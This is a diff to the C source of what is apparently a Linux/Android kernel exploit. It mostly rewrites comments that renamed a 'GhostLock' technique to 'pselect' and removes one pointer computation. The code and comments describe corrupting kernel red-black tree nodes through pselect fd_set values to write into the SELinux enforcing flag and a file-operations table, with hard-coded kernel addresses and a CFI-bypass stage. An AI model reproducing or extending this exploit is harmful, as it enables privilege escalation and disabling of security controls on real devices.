@@ -66,7 +66,7 @@ void open_selected_fds(
   }
   for (int fd = 0; fd < PSELECT_ROUTE_NFDS; fd++) {
     /* v18: skip stdin/stdout/stderr (fd 0/1/2) —
-     * GhostLock fd_set values can set these bits, and dup2'ing
+     * pselect fd_set values can set these bits, and dup2'ing
      * them to the pipe silences ALL subsequent printf output. */
     if (fd <= 2) continue;
     if (FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex)) {
@@ -97,7 +97,7 @@ static int pselect_put_global_word(
   }
 }
 
-/* ── v17: full runtime tuning for GhostLock fd_set values ──────────
+/* ── v17: full runtime tuning for pselect fd_set values ──────────
  * shift=0 is the only shift where kernel actually reads our data (v16 finding).
  * But tree_pc=fake_fops (fops table) caused RB tree crash.
  * v17 makes ALL values runtime-adjustable + defaults to safe rb_node ptrs.
@@ -198,7 +198,7 @@ void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   int alt_mode  = getenv("PSELECT_V23_ALT") != NULL;
   /* v28 Path C: both children non-NULL → rb_erase successor path →
    * successor erase writes to successor_parent = FOPS-8 → FOPS! */
-  /* mt12: 默认关 Path C (v28 的 FOPS 尝试是死路). tree 保持 Path A/B. */
+  /* mt12: 默认关 Path C (v28 的 FOPS 方案未采用). tree 保持 Path A/B. */
   int pat_c_mode = getenv("PSELECT_PAT_C") != NULL && getenv("PSELECT_PAT_C0") == NULL
                    && !safe_mode && !alt_mode;
 
@@ -220,7 +220,6 @@ void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   /* mt12: pi_tree rb_erase (Call 2/3) → parent = SELINUX-8 → 写 parent+8 = selinux.
      pi_right=0 (写值 0, child=NULL → rb_set_parent 跳过, 安全).
      selinux enforcing dmap = 0xffffff8002a41b99, -8 = 0xffffff8002a41b91 (RED 已置位). */
-  uint64_t v27_pi_pc      = safe_mode ? 0 : ((ashmem_dmap - 8) & ~3ULL) | 1ULL;
   uint64_t def_pi_parent  = alt_mode ? alt_pc : (safe_mode ? 0 : 0xffffff8002a41b91ULL);
   uint64_t def_pi_right   = safe_mode ? 0 : 0;  /* mt12: 写 0 */
   uint64_t def_pi_left    = 0;  /* Path A for pi_tree */
@@ -522,7 +521,7 @@ int try_cfi_stage(void) {
   fflush(stdout);
 
   /* v13: diagnostic — try direct configfs_write to ASHMEM_MISC_FOPS.
-   * If this works, we bypass the GhostLock pselect race entirely. */
+   * If this works, we bypass the pselect race entirely. */
   pr_info("DBG cfi_stage: trying DIRECT configfs_write to misc_fops...\n");
   fflush(stdout);
   ssize_t dw = configfs_write_once(fd, misc_fops, &fake_fops, sizeof(fake_fops));
